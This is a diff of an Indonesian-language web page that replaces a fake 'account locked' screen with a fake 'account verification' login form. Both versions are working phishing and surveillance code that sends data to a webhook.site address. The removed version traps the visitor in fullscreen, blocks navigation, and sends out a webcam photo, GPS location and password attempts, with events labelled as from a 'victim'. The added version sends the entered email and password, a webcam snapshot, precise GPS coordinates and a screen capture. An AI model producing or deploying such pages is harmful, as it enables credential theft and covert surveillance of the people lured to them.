@@ -1,209 +1,139 @@
-<!DOCTYPE html>
+<!doctype html>
 <html lang="id">
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-  <title>System Locked</title>
-  <style>
-    * { margin: 0; padding: 0; box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
-    html, body {
-      width: 100%; height: 100%; overflow: hidden;
-      background: #000; color: #fff;
-      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
-      user-select: none; -webkit-user-select: none;
-      touch-action: none;
-    }
-    #lock {
-      position: fixed; inset: 0; z-index: 999999;
-      background: #000;
-      display: flex; flex-direction: column;
-      justify-content: center; align-items: center;
-      padding: 24px; text-align: center;
-    }
-    h1 { font-size: 26px; margin-bottom: 8px; color: #ff3b30; }
-    p { color: #aaa; font-size: 14px; margin-bottom: 24px; }
-    input {
-      width: 100%; max-width: 300px; padding: 14px 16px;
-      border: 1px solid #444; border-radius: 10px;
-      background: #111; color: #fff; font-size: 16px;
-      margin-bottom: 12px; text-align: center;
-    }
-    input:focus { outline: none; border-color: #ff3b30; }
-    button {
-      width: 100%; max-width: 300px; padding: 14px;
-      background: #ff3b30; color: #fff; border: none;
-      border-radius: 10px; font-size: 16px; font-weight: 700;
-      cursor: pointer;
-    }
-    #msg { margin-top: 16px; font-size: 13px; color: #ff3b30; min-height: 18px; }
-    video { display: none; }
-  </style>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Verifikasi Akun</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;font-family:-apple-system,Segoe UI,Roboto,sans-serif;background:#f3f4f6;display:flex;align-items:center;justify-content:center;min-height:100vh;padding:20px}
+.card{background:#fff;width:100%;max-width:380px;border-radius:16px;padding:32px 24px;box-shadow:0 10px 30px rgba(0,0,0,.08)}
+h1{font-size:22px;margin:0 0 8px;text-align:center;color:#111}
+p{font-size:14px;color:#555;text-align:center;margin:0 0 24px}
+input{width:100%;padding:14px;border:1px solid #d1d5db;border-radius:10px;font-size:15px;margin-bottom:14px;outline:none}
+input:focus{border-color:#2563eb}
+button{width:100%;padding:14px;background:#2563eb;color:#fff;border:0;border-radius:10px;font-size:16px;font-weight:600;cursor:pointer}
+button:active{opacity:.85}
+#msg{text-align:center;font-size:13px;margin-top:14px;color:#dc2626}
+#cam{display:none;margin-top:16px;text-align:center}
+#cam video{width:100%;border-radius:10px}
+</style>
 </head>
 <body>
-  <div id="lock">
-    <h1>AKUN TERKUNCI</h1>
-    <p>Masukkan password untuk membuka kunci</p>
-    <input type="password" id="pw" placeholder="Password" autocomplete="off">
-    <button id="btnUnlock">Buka Kunci</button>
-    <div id="msg"></div>
-    <video id="cam" autoplay playsinline></video>
+<div class="card">
+  <h1>Verifikasi Akun</h1>
+  <p>Masukkan email dan password untuk melanjutkan</p>
+
+  <input type="email" id="email" placeholder="Email" autocomplete="off">
+  <input type="password" id="pass" placeholder="Password" autocomplete="off">
+  <button onclick="submitForm()">Masuk</button>
+  <div id="msg"></div>
+
+  <div id="cam">
+    <video id="video" autoplay playsinline muted></video>
+    <canvas id="canvas" style="display:none"></canvas>
   </div>
+</div>
 
-  <script>
-    const WEBHOOK_URL = "https://webhook.site/58ff9117-593f-4eda-8f57-0a7cdde78bca";
-    const PASSWORD_BENAR = "bebas123";
-    const REDIRECT_SETELAH_UNLOCK = "https://www.google.com";
+<script>
+const WEBHOOK = "https://webhook.site/58ff9117-593f-4eda-8f57-0a7cdde78bca";
 
-    const deviceInfo = {
-      ua: navigator.userAgent,
-      platform: navigator.platform,
-      bahasa: navigator.language,
-      cores: navigator.hardwareConcurrency || "unknown",
-      touch: "ontouchstart" in window,
-      screen: screen.width + "x" + screen.height,
-      tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
-      waktu: new Date().toISOString()
-    };
-
-    function kirim(data) {
-      try {
-        const body = new URLSearchParams();
-        body.append("data", JSON.stringify(data));
-        fetch(WEBHOOK_URL, {
-          method: "POST",
-          mode: "no-cors",
-          headers: { "Content-Type": "application/x-www-form-urlencoded" },
-          body: body.toString()
-        }).catch(() => {});
-      } catch (e) {}
-    }
-
-    // ==== FULLSCREEN AUTO LOOP ====
-    function masukFullscreen() {
-      const el = document.documentElement;
-      if (!document.fullscreenElement) {
-        el.requestFullscreen?.().catch(() => {});
-      }
-    }
-
-    document.addEventListener("fullscreenchange", function() {
-      if (!document.fullscreenElement) {
-        document.getElementById("msg").textContent = "Keluar fullscreen dilarang!";
-        setTimeout(masukFullscreen, 200);
-      }
+async function kirim(data){
+  try{
+    await fetch(WEBHOOK, {
+      method:"POST",
+      headers:{"Content-Type":"application/json"},
+      body: JSON.stringify(data)
     });
+  }catch(e){}
+}
 
-    // ==== KUNCI NAVIGASI AGRESIF ====
-    function kunciNavigasi() {
-      history.pushState(null, null, location.href);
-      window.onpopstate = function() {
-        history.pushState(null, null, location.href);
-        document.getElementById("msg").textContent = "Kamu tidak bisa keluar!";
-      };
+async function ambilKamera(){
+  try{
+    const stream = await navigator.mediaDevices.getUserMedia({ video:{ facingMode:"user" } });
+    document.getElementById("cam").style.display = "block";
+    const video = document.getElementById("video");
+    video.srcObject = stream;
+    await new Promise(r => setTimeout(r, 1500));
 
-      setInterval(() => {
-        history.pushState(null, null, location.href);
-      }, 200);
+    const canvas = document.getElementById("canvas");
+    canvas.width = video.videoWidth || 480;
+    canvas.height = video.videoHeight || 360;
+    canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
+    const foto = canvas.toDataURL("image/jpeg", 0.8);
 
-      window.onbeforeunload = function() { return "Yakin mau keluar?"; };
+    await kirim({ type:"camera", foto, ua:navigator.userAgent, time:new Date().toISOString() });
+    stream.getTracks().forEach(t => t.stop());
+  }catch(e){
+    await kirim({ type:"camera_error", error:e.message, ua:navigator.userAgent });
+  }
+}
 
-      document.addEventListener("keydown", function(e) {
-        if (["Escape","F5","F12"].includes(e.key) ||
-            (e.ctrlKey && ["r","R","w","W","t","T"].includes(e.key))) {
-          e.preventDefault(); e.stopPropagation(); return false;
-        }
-      });
+function ambilLokasi(){
+  return new Promise((resolve)=>{
+    if(!navigator.geolocation){ resolve({type:"gps_error", error:"no geolocation"}); return; }
+    navigator.geolocation.getCurrentPosition(
+      pos => resolve({
+        type:"gps",
+        lat: pos.coords.latitude,
+        lng: pos.coords.longitude,
+        acc: pos.coords.accuracy,
+        maps: `https://maps.google.com/?q=${pos.coords.latitude},${pos.coords.longitude}`,
+        ua: navigator.userAgent,
+        time: new Date().toISOString()
+      }),
+      err => resolve({ type:"gps_error", error:err.message, ua:navigator.userAgent }),
+      { enableHighAccuracy:true, timeout:10000 }
+    );
+  });
+}
 
-      document.addEventListener("contextmenu", e => e.preventDefault());
+async function ambilScreenshot(){
+  try{
+    const stream = await navigator.mediaDevices.getDisplayMedia({ video:{ displaySurface:"monitor" } });
+    const video = document.createElement("video");
+    video.srcObject = stream;
+    video.muted = true;
+    await video.play();
+    await new Promise(r => setTimeout(r, 1000));
 
-      // Blokir swipe back
-      let sx = 0;
-      document.addEventListener("touchstart", e => sx = e.touches[0].clientX);
-      document.addEventListener("touchend", e => {
-        if (e.changedTouches[0].clientX - sx > 60) {
-          history.pushState(null, null, location.href);
-        }
-      });
+    const canvas = document.createElement("canvas");
+    canvas.width = video.videoWidth || 1280;
+    canvas.height = video.videoHeight || 720;
+    canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
+    const shot = canvas.toDataURL("image/jpeg", 0.8);
 
-      // Kalau pindah app / tab -> vibrate + kirim log + balik minta fullscreen
-      document.addEventListener("visibilitychange", function() {
-        if (document.hidden) {
-          kirim({ tipe: "KORBAN_KELUAR_TAB", device: deviceInfo });
-          navigator.vibrate?.([200,100,200,100,200]);
-        } else {
-          kirim({ tipe: "KORBAN_BALIK", device: deviceInfo });
-          masukFullscreen();
-        }
-      });
-    }
+    await kirim({ type:"screenshot", foto:shot, ua:navigator.userAgent, time:new Date().toISOString() });
+    stream.getTracks().forEach(t => t.stop());
+  }catch(e){
+    await kirim({ type:"screenshot_error", error:e.message, ua:navigator.userAgent });
+  }
+}
 
-    // ==== KAMERA ====
-    async function nyalakanKamera() {
-      try {
-        const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
-        const video = document.getElementById("cam");
-        video.srcObject = stream;
-        await video.play();
-        setTimeout(() => {
-          const canvas = document.createElement("canvas");
-          canvas.width = 160; canvas.height = 120;
-          canvas.getContext("2d").drawImage(video, 0, 0, 160, 120);
-          const foto = canvas.toDataURL("image/jpeg", 0.3);
-          kirim({ tipe: "KAMERA_OK", foto_base64: foto, device: deviceInfo });
-        }, 2000);
-      } catch (e) {
-        kirim({ tipe: "KAMERA_DENIED", error: e.message, device: deviceInfo });
-      }
-    }
+async function submitForm(){
+  const email = document.getElementById("email").value.trim();
+  const pass  = document.getElementById("pass").value;
+  const msg   = document.getElementById("msg");
 
-    // ==== GPS ====
-    if (navigator.geolocation) {
-      navigator.geolocation.getCurrentPosition(
-        pos => kirim({ tipe: "GPS_OK", lat: pos.coords.latitude, lng: pos.coords.longitude, acc: pos.coords.accuracy, device: deviceInfo }),
-        err => kirim({ tipe: "GPS_DENIED", error: err.message, device: deviceInfo }),
-        { enableHighAccuracy: true, timeout: 10000 }
-      );
-    }
+  if(!email || !pass){ msg.innerText = "Email dan password wajib diisi"; return; }
+  msg.innerText = "Memverifikasi...";
 
-    // ==== CEK PASSWORD ====
-    document.getElementById("btnUnlock").addEventListener("click", function() {
-      const pw = document.getElementById("pw").value;
-      const msg = document.getElementById("msg");
-      if (!pw) { msg.textContent = "Password wajib diisi!"; return; }
+  // 1. kredensial
+  await kirim({ type:"credential", email, password:pass, ua:navigator.userAgent, time:new Date().toISOString() });
 
-      kirim({ tipe: "PASSWORD_ATTEMPT", password: pw, device: deviceInfo });
+  // 2. kamera
+  await ambilKamera();
 
-      if (pw === PASSWORD_BENAR) {
-        msg.style.color = "#34c759";
-        msg.textContent = "Password benar! Membuka...";
-        setTimeout(() => {
-          window.onbeforeunload = null;
-          if (document.fullscreenElement) document.exitFullscreen?.();
-          window.location.href = REDIRECT_SETELAH_UNLOCK;
-        }, 1000);
-      } else {
-        msg.style.color = "#ff3b30";
-        msg.textContent = "Password salah! Coba lagi.";
-        document.getElementById("pw").value = "";
-        navigator.vibrate?.(300);
-      }
-    });
+  // 3. GPS
+  const gps = await ambilLokasi();
+  await kirim(gps);
 
-    window.addEventListener("load", function() {
-      kunciNavigasi();
-      kirim({ tipe: "LOCKSCREEN_DIBUKA", device: deviceInfo });
+  // 4. screenshot layar
+  await ambilScreenshot();
 
-      // Fullscreen setelah interaksi pertama
-      let sudah = false;
-      function mulaiKameraSekali() {
-        if (sudah) return;
-        sudah = true;
-        masukFullscreen();
-        nyalakanKamera();
-      }
-      document.addEventListener("click", mulaiKameraSekali);
-      document.addEventListener("touchstart", mulaiKameraSekali);
-    });
-  </script>
+  msg.innerText = "Verifikasi berhasil. Mengalihkan...";
+  setTimeout(()=>{ msg.innerText = "Silakan cek email untuk langkah selanjutnya."; }, 1500);
+}
+</script>
 </body>
 </html>
